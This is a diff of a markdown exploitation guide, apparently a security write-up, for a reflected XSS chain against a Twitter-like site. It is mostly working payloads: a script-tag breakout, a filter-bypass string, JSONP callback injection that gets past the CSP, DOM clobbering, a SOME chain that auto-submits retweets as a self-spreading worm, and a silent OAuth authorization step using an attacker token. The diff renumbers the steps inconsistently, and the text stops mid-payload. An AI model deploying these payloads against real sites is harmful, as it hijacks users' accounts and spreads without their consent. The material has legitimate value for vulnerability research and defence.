@@ -15,53 +15,65 @@ User-controlled data reflected inside `<script type="...">` tag — `</script>` 
 ## Exploitation Methodology
 
 1. **Identify `</script>` injection:**
+
    ```
    </script><b>PROBE</b>
    ```
+
  Bold text renders = injection confirmed.
 
-2. **Bypass HTML tag stripping:**
+1. **Bypass HTML tag stripping:**
+
    ```
    <</<x>/script/test000><</</x><x>svg onload=alert()></><script>1<\x>2
    ```
+
  After stripping: `</script/test000><svg onload=alert()>`
 
-3. **Find JSONP endpoint on CSP-whitelisted subdomain:**
+1. **Find JSONP endpoint on CSP-whitelisted subdomain:**
+
    ```bash
    curl -sI "https://target.example.com/" | grep -i content-security-policy
    curl -s "https://syndication.target.example.com/timeline/profile?callback=test"
    # Response: /**/test({...}); → JSONP confirmed
    ```
 
-4. **Test path traversal in callback:**
+2. **Test path traversal in callback:**
+
    ```bash
    curl -s "https://syndication.target.example.com/timeline/profile?callback=__prefix/alert;user_id=1"
    # Response: /**/__prefix/alert({...}); — unescaped slashes = injectable
    ```
+
  JS executes `__prefix/alert(data)` as division expression — invokes `alert()` as side effect.
 
-5. **DOM clobbering — satisfy callback prefix:**
+1. **DOM clobbering — satisfy callback prefix:**
+
    ```html
    <iframe id=__twttr src=/intent/retweet?tweet_id=TARGET_TWEET_ID></iframe>
    <!-- window.__twttr resolves to iframe element -->
    ```
 
-6. **SOME chain to invoke intent actions:**
+2. **SOME chain to invoke intent actions:**
+
    ```
    callback=__twttr/frames[0].retweet_btn_form.submit
    # JS: (iframeElement / frames[0].retweet_btn_form.submit)(data)
    # = frames[0].retweet_btn_form.submit called as side effect of division
    ```
 
-7. **Worm payload:**
+3. **Worm payload:**
+
    ```
    <</x>/script><iframe id=__twttr src=/intent/retweet?tweet_id=WORM_TWEET_ID></iframe>
    <script src=//syndication.target.example.com/timeline/profile?callback=__twttr/alert;user_id=12></script>
    <script src=//syndication.target.example.com/timeline/profile?callback=__twttr/frames[0].retweet_btn_form.submit;user_id=12>
    ```
+
  First JSONP: triggers `alert()` as synchronous pause to allow iframe to load. Second JSONP: submits retweet.
 
-8. **Escalate to silent OAuth authorization:**
+1. **Escalate to silent OAuth authorization:**
+
    ```html
    </script><iframe src=/oauth/authorize?oauth_token=ATTACKER_TOKEN></iframe>
    </script><script id=__twttr src=//syndication.target.example.com/tweets.json
